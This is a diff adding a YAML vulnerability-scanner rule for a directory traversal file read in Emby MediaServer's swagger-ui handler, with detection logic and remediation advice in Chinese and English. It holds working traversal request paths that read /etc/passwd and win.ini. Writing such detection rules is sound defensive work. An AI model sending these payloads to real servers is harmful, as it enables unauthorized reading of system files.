@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-emby-swaggerui-traversal
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/emby/swagger-ui/../../../../../../../../../../../../etc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "swagger-ui 静态处理器未归一化路径，穿越读取 /etc/passwd"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/emby/swagger-ui/../../../../../../../../../../../../windows/win.ini"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "同链路读取 Windows win.ini（Windows 部署场景）"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:
+      [fonts]
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: [java]
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "Emby MediaServer swagger-ui 目录穿越任意文件读取"
+    Description: |
+      Emby MediaServer 3 的 /emby/swagger-ui 静态资源处理器对路径中的 ../ 序列未做归一化，攻击者可在 URL 中拼接多级 ../ 读取 Web 进程权限内的任意文件。
+      判定依据：响应体回显 /etc/passwd 的 root: 条目（Linux）或 win.ini 的 [fonts] 段（Windows），均为系统文件固定内容，正常页面不会出现，误报率低。
+      已知边界：仅验证 Web 进程可读的系统文件；Web 根目录外的权限受进程用户限制。
+    Solution: |
+      升级 Emby 至官方修复版本；限制 swagger-ui 静态处理器的路径归一化；以低权限用户运行服务。
+  en:
+    Name: "Emby MediaServer swagger-ui Directory Traversal File Read"
+    Description: |
+      The /emby/swagger-ui static handler in Emby MediaServer 3 fails to normalize ../ sequences, letting attackers read arbitrary files within the service account's reach by appending ../ chains.
+      Detection relies on the fixed content of system files echoed back: the root: entry of /etc/passwd (Linux) or the [fonts] section of win.ini (Windows) — neither appears in normal pages, so false positives are unlikely.
+      Known limits: only proves reads reachable by the service account.
+    Solution: |
+      Upgrade Emby to the patched release; normalize paths in static handlers; run the service under a low-privilege account.
